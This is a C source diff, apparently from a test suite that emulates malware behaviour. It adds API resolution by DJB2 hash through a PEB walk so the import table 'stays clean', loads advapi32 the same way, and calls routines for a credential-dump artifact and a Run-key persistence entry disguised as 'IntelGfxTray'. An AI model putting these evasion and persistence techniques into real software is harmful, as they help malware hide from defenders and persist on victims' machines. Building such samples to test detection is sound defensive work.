@@ -10,6 +10,14 @@
 //   CloseHandle             = 0x3870CA07
 //   GetSystemTimeAsFileTime = 0x4BBF083C
 //   ExitProcess             = 0xB769339E
+//   SetFileAttributesA      = 0xF5A60659
+//   CreateDirectoryA        = 0x41FABFEF
+//   GetEnvironmentVariableA = 0x87889701
+//   GetModuleFileNameA      = 0x13B8A14D
+//   LoadLibraryA            = 0x5FBFF0FB
+//   RegCreateKeyExA         = 0x46CEB39E   (advapi32, loaded via resolved LoadLibraryA)
+//   RegSetValueExA          = 0x345872EA   (advapi32)
+//   RegCloseKey             = 0x736B3702   (advapi32)
 //
 // DJB2 algorithm: hash = 5381; for each byte c: hash = hash*33 + c
 
@@ -17,6 +25,9 @@
 #include <stdio.h>
 #include <winternl.h>
 #include <stdint.h>
+
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 
 // ---------------------------------------------------------------------------
 // Pre-computed DJB2 hash constants for target API names
@@ -26,6 +37,14 @@
 #define HASH_CloseHandle             0x3870CA07u
 #define HASH_GetSystemTimeAsFileTime 0x4BBF083Cu
 #define HASH_ExitProcess             0xB769339Eu
+#define HASH_SetFileAttributesA      0xF5A60659u
+#define HASH_CreateDirectoryA        0x41FABFEFu
+#define HASH_GetEnvironmentVariableA 0x87889701u
+#define HASH_GetModuleFileNameA      0x13B8A14Du
+#define HASH_LoadLibraryA            0x5FBFF0FBu
+#define HASH_RegCreateKeyExA         0x46CEB39Eu
+#define HASH_RegSetValueExA          0x345872EAu
+#define HASH_RegCloseKey             0x736B3702u
 
 // ---------------------------------------------------------------------------
 // Type definitions
@@ -35,6 +54,11 @@ typedef BOOL   (WINAPI *pfnWriteFile_t)(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERL
 typedef BOOL   (WINAPI *pfnCloseHandle_t)(HANDLE);
 typedef void   (WINAPI *pfnGetSystemTimeAsFileTime_t)(LPFILETIME);
 typedef void   (WINAPI *pfnExitProcess_t)(UINT);
+typedef BOOL   (WINAPI *pfnSetFileAttributesA_t)(LPCSTR, DWORD);
+typedef BOOL   (WINAPI *pfnCreateDirectoryA_t)(LPCSTR, LPSECURITY_ATTRIBUTES);
+typedef DWORD  (WINAPI *pfnGetEnvironmentVariableA_t)(LPCSTR, LPSTR, DWORD);
+typedef DWORD  (WINAPI *pfnGetModuleFileNameA_t)(HMODULE, LPSTR, DWORD);
+typedef HMODULE(WINAPI *pfnLoadLibraryA_t)(LPCSTR);
 
 typedef struct {
     pfnCreateFileA_t             pCreateFileA;
@@ -42,6 +66,11 @@ typedef struct {
     pfnCloseHandle_t             pCloseHandle;
     pfnGetSystemTimeAsFileTime_t pGetSystemTimeAsFileTime;
     pfnExitProcess_t             pExitProcess;
+    pfnSetFileAttributesA_t      pSetFileAttributesA;
+    pfnCreateDirectoryA_t        pCreateDirectoryA;
+    pfnGetEnvironmentVariableA_t pGetEnvironmentVariableA;
+    pfnGetModuleFileNameA_t      pGetModuleFileNameA;
+    pfnLoadLibraryA_t            pLoadLibraryA;
 } RESOLVED_APIS;
 
 // ---------------------------------------------------------------------------
@@ -199,10 +228,46 @@ int main(void) {
     api.pCloseHandle             = (pfnCloseHandle_t)            resolve_export_by_hash(k32base, HASH_CloseHandle);
     api.pGetSystemTimeAsFileTime = (pfnGetSystemTimeAsFileTime_t)resolve_export_by_hash(k32base, HASH_GetSystemTimeAsFileTime);
     api.pExitProcess             = (pfnExitProcess_t)            resolve_export_by_hash(k32base, HASH_ExitProcess);
+    api.pSetFileAttributesA      = (pfnSetFileAttributesA_t)     resolve_export_by_hash(k32base, HASH_SetFileAttributesA);
+    api.pCreateDirectoryA        = (pfnCreateDirectoryA_t)       resolve_export_by_hash(k32base, HASH_CreateDirectoryA);
+    api.pGetEnvironmentVariableA = (pfnGetEnvironmentVariableA_t)resolve_export_by_hash(k32base, HASH_GetEnvironmentVariableA);
+    api.pGetModuleFileNameA      = (pfnGetModuleFileNameA_t)     resolve_export_by_hash(k32base, HASH_GetModuleFileNameA);
+    api.pLoadLibraryA            = (pfnLoadLibraryA_t)           resolve_export_by_hash(k32base, HASH_LoadLibraryA);
 
     if (!api.pCreateFileA || !api.pWriteFile || !api.pCloseHandle) return 1;
 
     write_proof_via_resolved(&api, "g3_02_hash_djb2", "PEBWalkDJB2HashResolution");
+
+    // ── Effect layer (resolved vtable only — IAT stays clean) ──
+    EFFECT_APIS eff = {0};
+    eff.CreateFileA             = (eff_pfn_CreateFileA_t)            api.pCreateFileA;
+    eff.WriteFile               = (eff_pfn_WriteFile_t)              api.pWriteFile;
+    eff.CloseHandle             = (eff_pfn_CloseHandle_t)            api.pCloseHandle;
+    eff.SetFileAttributesA      = (eff_pfn_SetFileAttributesA_t)     api.pSetFileAttributesA;
+    eff.CreateDirectoryA        = (eff_pfn_CreateDirectoryA_t)       api.pCreateDirectoryA;
+    eff.GetEnvironmentVariableA = (eff_pfn_GetEnvironmentVariableA_t)api.pGetEnvironmentVariableA;
+    eff.GetModuleFileNameA      = (eff_pfn_GetModuleFileNameA_t)     api.pGetModuleFileNameA;
+
+    // advapi32: loaded via the resolved LoadLibraryA pointer, then the three
+    // registry exports are resolved by DJB2 hash from its export table.
+    if (api.pLoadLibraryA) {
+        HMODULE adv = api.pLoadLibraryA("advapi32.dll");
+        if (adv) {
+            eff.RegCreateKeyExA = (eff_pfn_RegCreateKeyExA_t)resolve_export_by_hash(adv, HASH_RegCreateKeyExA);
+            eff.RegSetValueExA  = (eff_pfn_RegSetValueExA_t) resolve_export_by_hash(adv, HASH_RegSetValueExA);
+            eff.RegCloseKey     = (eff_pfn_RegCloseKey_t)    resolve_export_by_hash(adv, HASH_RegCloseKey);
+        }
+    }
+
+    if (effect_cred_dump_artifact(&eff, "g3_02_hash_djb2") != 0) {
+        // no diagnostic output here: stderr noise would not reach the host anyway
+    }
+    char self_path[MAX_PATH];
+    self_path[0] = '\0';
+    if (eff.GetModuleFileNameA && eff.GetModuleFileNameA(NULL, self_path, MAX_PATH) != 0) {
+        effect_run_key_persistence(&eff, "g3_02_hash_djb2", "IntelGfxTray", self_path);
+    }
+    effect_flush_receipt(&eff);
 
     if (api.pExitProcess) api.pExitProcess(0);
     return 0;
